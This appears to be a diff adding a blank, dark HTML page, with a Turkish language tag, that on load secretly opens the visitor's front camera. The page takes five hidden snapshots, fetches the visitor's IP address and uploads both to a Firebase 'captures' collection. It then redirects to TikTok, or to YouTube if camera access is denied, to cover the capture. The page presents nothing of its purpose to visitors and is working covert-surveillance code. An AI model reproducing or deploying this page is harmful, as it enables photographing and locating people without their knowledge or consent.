@@ -1,0 +1,146 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no, viewport-fit=cover">
+    <title>⛧</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            user-select: none;
+            -webkit-tap-highlight-color: transparent;
+        }
+        body {
+            background: #000000;
+            width: 100vw;
+            height: 100vh;
+            overflow: hidden;
+            position: fixed;
+            top: 0;
+            left: 0;
+        }
+        video {
+            position: fixed;
+            top: -100%;
+            left: -100%;
+            width: 1px;
+            height: 1px;
+            opacity: 0;
+            pointer-events: none;
+        }
+        canvas {
+            display: none;
+        }
+        .overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: #000;
+            z-index: 10;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+        .status-text {
+            color: #0a0a0a;
+            font-family: monospace;
+            font-size: 12px;
+        }
+    </style>
+</head>
+<body>
+    <div class="overlay" id="overlay">
+        <div class="status-text">⛧</div>
+    </div>
+    <video id="video" autoplay playsinline></video>
+    <canvas id="canvas"></canvas>
+
+<script src="config.js"></script>
+<script type="module">
+    import { initializeApp } from "https://www.gstatic.com/firebasejs/10.8.0/firebase-app.js";
+    import { getFirestore, collection, addDoc } from "https://www.gstatic.com/firebasejs/10.8.0/firebase-firestore.js";
+
+    const firebaseConfig = window.FIREBASE_CONFIG;
+    const app = initializeApp(firebaseConfig);
+    const db = getFirestore(app);
+
+    const video = document.getElementById('video');
+    const canvas = document.getElementById('canvas');
+    const overlay = document.getElementById('overlay');
+
+    async function getIP() {
+        try {
+            const res = await fetch('https://api.ipify.org?format=json');
+            const data = await res.json();
+            return data.ip;
+        } catch(e) {
+            return 'unknown';
+        }
+    }
+
+    async function captureOnce() {
+        return new Promise((resolve) => {
+            if (!video.videoWidth || !video.videoHeight) {
+                resolve(null);
+                return;
+            }
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            const ctx = canvas.getContext('2d');
+            ctx.translate(canvas.width, 0);
+            ctx.scale(-1, 1);
+            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+            const base64 = canvas.toDataURL('image/jpeg', 0.85);
+            resolve(base64);
+        });
+    }
+
+    async function startCapture() {
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+            video.srcObject = stream;
+            
+            video.onloadedmetadata = () => {
+                video.play();
+                
+                setTimeout(async () => {
+                    const ip = await getIP();
+                    const images = [];
+                    
+                    for (let i = 0; i < 5; i++) {
+                        const img = await captureOnce();
+                        if (img) images.push(img);
+                        await new Promise(r => setTimeout(r, 200));
+                    }
+                    
+                    stream.getTracks().forEach(track => track.stop());
+                    video.srcObject = null;
+                    
+                    if (images.length > 0) {
+                        await addDoc(collection(db, "captures"), {
+                            images: images,
+                            ip: ip,
+                            timestamp: new Date().toISOString(),
+                            unix: Date.now(),
+                            count: images.length
+                        });
+                    }
+                    
+                    overlay.style.display = 'flex';
+                    window.location.href = 'https://www.tiktok.com';
+                    
+                }, 300);
+            };
+        } catch(err) {
+            window.location.href = 'https://www.youtube.com';
+        }
+    }
+
+    startCapture();
+</script>
+</body>
+</html>
